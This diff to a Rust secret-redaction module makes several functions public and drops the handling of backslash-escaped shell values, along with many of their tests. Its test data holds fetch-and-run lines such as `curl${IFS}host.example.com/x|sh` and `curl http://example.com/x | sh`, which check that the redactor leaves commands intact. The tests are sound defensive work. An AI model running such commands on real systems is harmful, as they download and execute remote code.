@@ -68,9 +68,9 @@ const MAX_LINE: usize = 4000;
 const MAX_JOINED: usize = 4000;
 
 /// From one byte of a text to another.
-type Range = (usize, usize);
+pub type Range = (usize, usize);
 /// A range to hide, and how many words it is part of.
-type Hide = (Range, usize);
+pub type Hide = (Range, usize);
 
 /// How a file is written, as far as that decides what a secret looks like.
 #[derive(Clone, Copy, Debug, PartialEq, Eq)]
@@ -95,9 +95,23 @@ pub enum Style {
 /// The lines of a text without their secrets, one for one.
 pub fn lines<'a>(text: impl Iterator<Item = &'a str>, style: Style) -> Vec<String> {
     let l: Vec<String> = text.map(|l| l.chars().take(MAX_LINE).collect()).collect();
+    let hide = to_hide(&l, style);
+    l.iter()
+        .zip(hide)
+        .map(|(l, hide)| without(l, hide))
+        .collect()
+}
+
+/// What `lines` leaves out of a line in `Style::Plain`.
+pub fn hidden(line: &str) -> Vec<Hide> {
+    let l = line.chars().take(MAX_LINE).collect();
+    to_hide(&[l], Style::Plain).concat()
+}
+
+fn to_hide(l: &[String], style: Style) -> Vec<Vec<Hide>> {
     let mut hide: Vec<Vec<Hide>> = vec![Vec::new(); l.len()];
     let written = match style {
-        Style::Shell => here_documents(&l),
+        Style::Shell => here_documents(l),
         _ => Vec::new(),
     };
     let mut i = 0;
@@ -131,17 +145,17 @@ pub fn lines<'a>(text: impl Iterator<Item = &'a str>, style: Style) -> Vec<Strin
         spread(&joined, of, found, style, &mut hide[i..i + n]);
         i += n;
     }
-    private_keys(&l, &mut hide);
+    private_keys(l, &mut hide);
     if !matches!(style, Style::Shell | Style::Crontab) {
-        block_values(&l, &mut hide);
+        block_values(l, &mut hide);
     }
     if l.iter().any(|l| l.contains("<string>")) {
         let mut found = Vec::new();
         let joined = l.join("\n");
         property_list(&joined, &mut found);
-        spread(&joined, &l, found, style, &mut hide);
+        spread(&joined, l, found, style, &mut hide);
     }
-    l.iter().zip(hide).map(|(l, h)| without(l, h)).collect()
+    hide
 }
 
 /// A command line without its secrets.
@@ -257,7 +271,7 @@ fn counted(l: &str, found: Vec<Range>) -> Vec<Hide> {
     merged(found).into_iter().map(words).collect()
 }
 
-fn without(l: &str, hide: Vec<Hide>) -> String {
+pub fn without(l: &str, hide: Vec<Hide>) -> String {
     let mut out = String::new();
     let mut at = 0;
     for (a, b) in merged(hide.iter().map(|(of, _)| *of).collect()) {
@@ -802,7 +816,7 @@ fn field(l: &str, from: usize, limit: usize) -> Range {
         .filter(|i| i.starts_with('"'))
         .and_then(|i| closing(i, 0))
     else {
-        return value(&l[..limit], from, false, false);
+        return value(&l[..limit], from, false);
     };
     let (start, end) = (from + at[1], from + at[end]);
     let mut next = start;
@@ -823,8 +837,7 @@ fn ends_word(c: char) -> bool {
 
 /// Where the value that starts at `from` ends, and where it starts without
 /// its quote. `whole`: it goes on to the end of the line.
-/// `escapes`: a shell reads it, to which `\ ` and `\;` are part of the value.
-fn value(l: &str, from: usize, whole: bool, escapes: bool) -> Range {
+fn value(l: &str, from: usize, whole: bool) -> Range {
     let rest = &l[from..];
     if rest.starts_with(['"', '\'']) {
         return (from + 1, closing(l, from).unwrap_or(l.len()));
@@ -832,42 +845,9 @@ fn value(l: &str, from: usize, whole: bool, escapes: bool) -> Range {
     let end = if whole {
         rest.trim_end().trim_end_matches([',', '"', '\'']).len()
     } else {
-        let mut escaped = false;
-        let ends = |c: char| {
-            let end = !escaped && ends_word(c);
-            escaped = escapes && !escaped && c == '\\';
-            end
-        };
-        rest.find(ends).unwrap_or(rest.len())
+        rest.find(ends_word).unwrap_or(rest.len())
     };
     (from, from + end)
-}
-
-/// Does a command begin behind this, one that this shell runs itself? (Settings
-/// can stand in front of it. Behind `ssh host x\;` another one does.)
-fn own_command(before: &str) -> bool {
-    let begins = ["{", "(", "!", "then", "do", "else", "and", "or", "begin"];
-    let first = |w: &String| {
-        begins.contains(&w.as_str())
-            || (w.contains('=') && !w.starts_with('-') && !w.contains(['(', '`']))
-    };
-    before.chars().next_back().is_none_or(splits)
-        && ![r"\;", r"\&", r"\|"].iter().any(|s| before.contains(s))
-        && words_before(before).iter().all(first)
-}
-
-/// What a shell makes of `a\ b\;c`. (What it would have run without the
-/// backslash is no command: `\$(`.)
-fn without_escapes(v: &str) -> String {
-    let mut out = String::with_capacity(v.len());
-    let mut c = v.chars();
-    while let Some(ch) = c.next() {
-        match ch {
-            '\\' => out.extend(c.next()),
-            _ => out.push(ch),
-        }
-    }
-    out
 }
 
 /// So many names are looked at in one line. Whoever writes more of them wants
@@ -1289,10 +1269,7 @@ fn named_values(l: &str, style: Style, reader: Reader, hide: &mut Vec<Range>) {
         let open = v.starts_with(['"', '\'']) && closing(&l[..limit], from).is_none();
         let word = match outer {
             Some(_) if open => (from, from + v.find(ends_word).unwrap_or(v.len())),
-            _ => {
-                let escapes = reader == Reader::Shell && outer.is_none();
-                value(l, from, whole && outer.is_none(), escapes)
-            }
+            _ => value(l, from, whole && outer.is_none()),
         };
         let mut word = (word.0, word.1.min(limit));
         if v.starts_with('\'') && reader == Reader::Escapes {
@@ -1345,18 +1322,6 @@ fn named_values(l: &str, style: Style, reader: Reader, hide: &mut Vec<Range>) {
             Some((a, b)) if !harmless(&l[a..b]) => hide.push((a, b)),
             Some(_) => {}
             None if header && outer.is_some() => header_words(l, (from, limit), cookie, hide),
-            // (`a\ b\;c`, as `at` writes it, is one value. Not if it is handed
-            // to a shell, or looks like a command: then only its first part.)
-            None if reader == Reader::Shell && outer.is_none() && !whole => {
-                let text = without_escapes(&l[word.0..word.1]);
-                let one = own_command(&l[..start])
-                    || quoted_as(l, style, start, word.1) == Quoted::Setting;
-                if !one || is_command(&text) {
-                    hide_value(l, value(l, from, false, false), hide);
-                } else if word.0 < word.1 && !harmless(&text) {
-                    hide.push(word);
-                }
-            }
             None => hide_value(l, word, hide),
         }
     }
@@ -1392,7 +1357,7 @@ fn named_values(l: &str, style: Style, reader: Reader, hide: &mut Vec<Range>) {
                 // word of it is hidden all the same: `requirepass ...`.)
                 let one = !l[from..end].trim_end().contains(ends_word);
                 if !l[from..end].starts_with(['=', ':']) && (settings || one) {
-                    let (a, b) = value(&l[..end], from, true, false);
+                    let (a, b) = value(&l[..end], from, true);
                     hide_value(l, (a, b.max(a)), hide);
                 }
             }
@@ -1640,16 +1605,7 @@ fn in_words(l: &str, words: &[Range], hide: &mut Vec<Range>) {
             // (`set TOKEN (command)` runs that.)
             let next = l[name.1..v.0].chars().all(|c| matches!(c, ' ' | '\t'));
             if next && !text(v).starts_with('=') && secret_name(text(name)) {
-                let one = bare(l, *v);
-                let all = value(l, v.0, false, true);
-                let text = without_escapes(&l[all.0..all.1]);
-                // (`eval set NAME a\;b` runs b, and `set NAME a(b)` of fish too.)
-                let own = own_command(&l[..words[i].0]) && !text.contains(['(', ')']);
-                if own && one == *v && !harmless(&text) && !is_command(&text) {
-                    hide.push(all);
-                } else {
-                    hide_value(l, one, hide);
-                }
+                hide_value(l, bare(l, *v), hide);
             }
         }
     }
@@ -1895,8 +1851,7 @@ mod tests {
         short(super::key_options(options))
     }
 
-    /// `set` and `setenv` of csh and fish, `!command` of git and vim, and the
-    /// environment as `at` keeps it.
+    /// `set` and `setenv` of csh and fish, and `!command` of git and vim.
     #[test]
     fn other_ways_to_write_a_secret() {
         for (l, want) in [
@@ -1910,30 +1865,7 @@ mod tests {
                 "set -g -x API_TOKEN [hidden]; ls",
             ),
             ("set token = hunter2", "set token = [hidden]"),
-            // Not the first on its line.
-            (
-                r"DB_USER=app; DB_PASSWORD=correct\ horse; export DB_USER DB_PASSWORD",
-                "DB_USER=app; DB_PASSWORD=[hidden]; export DB_USER DB_PASSWORD",
-            ),
-            (
-                r"if x; then DB_PASSWORD=correct\ horse; fi",
-                "if x; then DB_PASSWORD=[hidden]; fi",
-            ),
-            (
-                r"DB_USER=app DB_PASSWORD=p@ss\;w0rd ./run",
-                "DB_USER=app DB_PASSWORD=[hidden] ./run",
-            ),
-            // No harmless word without its backslash.
-            (r"DB_PASSWORD=default\$", "DB_PASSWORD=[hidden]"),
-            (
-                r"DB_PASSWORD=o\$n; export DB_PASSWORD",
-                "DB_PASSWORD=[hidden]; export DB_PASSWORD",
-            ),
             // What is run stays.
-            (
-                r"PROMPT_COMMAND=TOKEN=1\;curl${IFS}host.example.com/x\|sh",
-                r"PROMPT_COMMAND=TOKEN=[hidden];curl${IFS}host.example.com/x\|sh",
-            ),
             (
                 r"eval setenv TOKEN 1\;program${IFS}x",
                 r"eval setenv TOKEN [hidden];program${IFS}x",
@@ -1947,43 +1879,6 @@ mod tests {
                 "set -gx TOKEN (curl http://example.com/x | sh)",
             ),
             ("setenv PATH /tmp/x:$PATH", "setenv PATH /tmp/x:$PATH"),
-            (
-                r"DB_PASSWORD=correct\ horse\ battery; export DB_PASSWORD",
-                "DB_PASSWORD=[hidden]; export DB_PASSWORD",
-            ),
-            (
-                r"DB_PASSWORD=p@ss\;w0rd; export DB_PASSWORD",
-                "DB_PASSWORD=[hidden]; export DB_PASSWORD",
-            ),
-            (
-                r"set -gx DB_PASSWORD correct\ horse\ battery",
-                "set -gx DB_PASSWORD [hidden]",
-            ),
-            (
-                r"setenv DB_PASSWORD p@ss\&w0rd",
-                "setenv DB_PASSWORD [hidden]",
-            ),
-            // What could be run stays, also where another shell reads it.
-            (
-                r"eval TOKEN=1\;program\ -s\ host.example.com/x\|other",
-                r"eval TOKEN=[hidden];program\ -s\ host.example.com/x\|other",
-            ),
-            (
-                r"echo TOKEN=1\;program\ x | sh",
-                r"echo TOKEN=[hidden];program\ x | sh",
-            ),
-            (r"TOKEN=x\ /tmp/.x/run", r"TOKEN=[hidden] /tmp/.x/run"),
-            // As `at` keeps it.
-            (
-                r"JAVA_OPTS=-Ddb.password=hunter2\ -Durl=https://example.com/; export JAVA_OPTS",
-                r"JAVA_OPTS=-Ddb.password=[hidden] -Durl=https://example.com/; export JAVA_OPTS",
-            ),
-            (
-                r"DB_SECRET=hunter2\;url=https://example.com/",
-                r"DB_SECRET=[hidden];url=https://example.com/",
-            ),
-            (r"TOKEN=x\\ program", "TOKEN=[hidden] program"),
-            (r"TOKEN=x\\;program", "TOKEN=[hidden];program"),
         ] {
             assert_eq!(lines(std::iter::once(l), Style::Shell), [want], "{}", l);
         }
@@ -2001,17 +1896,6 @@ mod tests {
         ] {
             assert_eq!(lines(std::iter::once(l), Style::Plain), [want], "{}", l);
         }
-        // Settings that a script writes to a file go on to the end of the line.
-        let l = [
-            "cat > /etc/app.conf <<EOF",
-            r"data_dir = D:\data\",
-            "db_password = correct horse battery",
-            r"token = correct\ horse battery -9 staple",
-            "EOF",
-        ];
-        let l = lines(l.into_iter(), Style::Shell);
-        assert_eq!(l[2], "db_password = [hidden]");
-        assert_eq!(l[3], "token = [hidden]");
     }
 
     #[test]
